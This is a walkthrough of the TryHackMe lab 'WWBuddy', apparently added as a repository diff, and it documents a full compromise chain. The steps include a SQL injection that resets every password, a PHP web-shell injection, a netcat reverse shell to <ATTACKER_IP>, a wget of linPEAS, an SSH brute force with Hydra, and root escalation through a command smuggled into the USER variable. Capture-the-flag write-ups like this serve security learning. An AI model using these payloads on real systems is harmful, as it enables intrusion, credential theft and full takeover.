@@ -1,0 +1,166 @@
+#  WWBuddy — TryHackMe Walkthrough
+
+> **Disclaimer:** This guide is for learning on *authorized* systems only — like TryHackMe labs or your own test machines. Do **not** try this on real servers.
+
+## **Tools & Setup**
+
+**You’ll need:**
+
+* Kali Linux or TryHackMe AttackBox
+* Tools: `nmap`, `gobuster`, `hydra`, `nc` (netcat), `wget`, `python3`, optionally Burp Suite
+* SSH client
+* (Optional) Ghidra/IDA for reverse-engineering binaries
+
+**Optional: map hostname to IP**
+echo "<BOX_IP> wwbuddy.thm" | sudo tee -a /etc/hosts
+
+Now you can use `wwbuddy.thm` instead of the raw IP.
+
+## **1 — Reconnaissance**
+
+### Nmap Scan
+nmap -sV -sC wwbuddy.thm -oN nmap.txt
+
+* `-sV` → detect service versions
+* `-sC` → run default scripts
+
+**Expected:**
+
+* `22/tcp` → SSH
+* `80/tcp` → HTTP (Apache)
+
+## **2 — Web Enumeration**
+
+### Directory Brute Force
+gobuster dir -u http://wwbuddy.thm/ -w /usr/share/wordlists/common.txt -t 50 -o gobuster.txt
+
+You’ll likely find:
+/admin
+/api
+/change
+/images
+/login
+/register
+/profile
+/styles
+/js
+/index.php
+
+## **3 — Create an Account**
+
+1. Visit `http://wwbuddy.thm/`
+2. Register with a username, email, DOB, password
+3. Log in → messaging dashboard appears
+
+## **4 — SQL Injection: Mass Password Change**
+
+The username update form is vulnerable.
+
+**Payload for username field:**
+l' or 1=1 -- -
+
+Then change your password to:
+adminadmin
+
+This forces the SQL `WHERE` clause to match all rows → all accounts now have password `adminadmin`.
+
+Now you can log in as:
+
+WWBuddy / adminadmin
+
+## **5 — Code Injection via Admin Panel**
+
+The `/admin` page reflects unsanitized user data. If you set your username to PHP code, it gets executed.
+
+**Example:**
+
+```php
+<?php system($_GET['cmd']); ?>
+Then visit:
+http://wwbuddy.thm/admin/?cmd=cat%20/etc/passwd
+
+Boom — remote command execution.
+
+## **6 — Reverse Shell**
+
+Start listener:
+nc -lvnp 9001
+
+From the injected `cmd` parameter, send a reverse shell payload (URL-encoded):
+rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER_IP> 9001 >/tmp/f
+
+Once connected, upgrade your shell:
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm-256color
+
+Background + foreground trick:
+CTRL+Z
+stty raw -echo; fg
+
+## **7 — Local Enumeration**
+
+Run linPEAS:
+wget http://<ATTACKER_IP>:8000/linpeas.sh
+chmod +x linpeas.sh
+./linpeas.sh
+
+Key finding: `/var/log/mysql/general.log` contains sensitive queries.
+
+## **8 — Credentials in MySQL Logs**
+cat /var/log/mysql/general.log | grep -i roberto
+
+You may find Roberto’s password in plaintext.
+
+SSH in:
+ssh roberto@wwbuddy.thm
+
+## **9 — User Flag**
+
+Check Roberto’s home:
+ls -la /home/roberto
+cat /home/roberto/importante.txt
+
+This file contains the **user flag** and hints (e.g., Jenny’s birthday).
+
+## **10 — Brute-Forcing Jenny’s Password**
+
+Make a date list (e.g., August 1994):
+08/01/1994
+08/02/1994
+...
+
+Run Hydra:
+hydra -l jenny -P datelist.txt wwbuddy.thm ssh
+
+SSH in:
+ssh jenny@wwbuddy.thm
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+
+## **11 — Privilege Escalation via `/bin/authenticate`**
+
+Find SUID binaries:
+find / -type f -perm -4000 -ls 2>/dev/null
+
+You’ll see `/bin/authenticate`.
+
+Analysis (via Ghidra/`strings`) shows it:
+
+* Runs `system()` with `USER` env variable inside the command string
+* Runs this as **root** (setuid)
+
+Exploit:
+export USER="jenny; bash"
+./authenticate
+
+You now have a root shell:
+id
+
+## **12 — Root Flag**
+cat /root/root.txt
+
+## **Key Takeaways**
+
+* Always use parameterized SQL queries
+* Never inject unsanitized user input into code
+* Avoid storing sensitive info in logs
+* Remove setuid root binaries unless absolutely necessary
